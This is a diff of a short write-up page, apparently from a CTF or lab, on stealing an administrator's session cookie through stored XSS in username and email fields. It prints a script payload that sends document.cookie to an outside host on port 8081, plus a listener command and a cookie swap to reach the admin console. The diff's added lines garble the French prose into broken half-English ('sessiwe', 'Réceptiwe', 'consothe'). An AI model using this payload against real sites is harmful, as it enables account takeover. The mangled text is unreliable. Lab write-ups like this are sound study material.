@@ -1,26 +1,29 @@
 ---
 icon: code
+hidden: true
+noIndex: true
+noRobotsIndex: true
 ---
 
-# XSS - vol du cookie de session
+# XSS Session Cookie Stealing
 
-## Vulnérabilité XSS
+## XSS
 
-L’application accepte les champs _nom d’utilisateur_ et _email_ sans filtrage approprié. Cela permet l’injection de scripts malveillants.
+L’application accepte the fields _nom d’user_ et _email_ sans filtrage approprié. This allows l’injection de scripts malveillants.
 
 <figure><img src="../../.gitbook/assets/{7E675F74-A87C-400F-8F48-032113ADFC7A}.png" alt=""><figcaption></figcaption></figure>
 
 **Payload XSS**
 
-On crée un utilisateur avec le nom suivant :
+We crée a user with the nom suivant :
 
 ```javascript
 <script>document.location='http://10.10.14.154:8081/?c='+document.cookie;</script>
 ```
 
-**Réception du cookie admin**
+**Réceptiwe of the cookie admin**
 
-On écoute sur le port 8081 :
+We listener sur port 8081 :
 
 ```bash
 python -m http.server 8081
@@ -28,10 +31,10 @@ python -m http.server 8081
 
 <figure><img src="../../.gitbook/assets/{D2B4E367-F711-49BC-8357-6FCD46C36B45}.png" alt=""><figcaption></figcaption></figure>
 
-Une fois le cookie capturé, on obtient la session de l’administrateur :
+Once the cookie capturé, we obtient the sessiwe de l’administrateur :
 
 <figure><img src="../../.gitbook/assets/image (2934).png" alt=""><figcaption></figcaption></figure>
 
-On modifie notre cookie de session pour celui de l’admin et accédons à la **console d'administration**.
+We modifie notre cookie de sessiwe to celui de l’admin et accédons to the **consothe d'administration**.
 
 <figure><img src="../../.gitbook/assets/image (2935).png" alt=""><figcaption></figcaption></figure>
